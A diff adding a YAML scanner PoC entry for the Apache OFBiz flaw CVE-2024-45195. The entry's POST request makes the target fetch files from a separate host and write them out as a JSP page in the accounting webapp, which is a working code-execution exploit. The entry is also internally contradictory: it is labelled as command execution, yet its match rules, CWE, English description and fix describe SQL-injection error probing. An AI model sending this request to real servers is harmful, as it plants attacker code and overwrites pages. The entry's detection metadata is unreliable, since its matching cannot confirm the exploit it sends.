@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2186
+CVEId: CVE-2024-45195
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /webtools/control/forgotPassword/viewdatafile
+    Headers: |-
+      Cookie: OFBiz.Visitor=10100
+      Priority: u=0, i
+      Content-Type: application/x-www-form-urlencoded
+    PostData: DATAFILE_LOCATION=http://127.0.0.1:8888/rcereport.csv&DATAFILE_SAVE=./applications/accounting/webapp/accounting/index.jsp&DATAFILE_IS_URL=true&DEFINITION_LOCATION=http://127.0.0.1:8888/rceschema.xml&DEFINITION_IS_URL=true&DEFINITION_NAME=rce
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - ofbiz
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache OFBiz 命令执行漏洞分析（CVE-2024-45195、CVE-2024-45507）
+    Description: |-
+      原创 元亨-blckder02 中孚安全技术研究 2024-11-13 17:31
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: Apache OFBiz 命令执行漏洞分析（CVE-2024-45195、CVE-2024-45507）
+  en:
+    Name: Apache SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Apache
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2024-45195
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
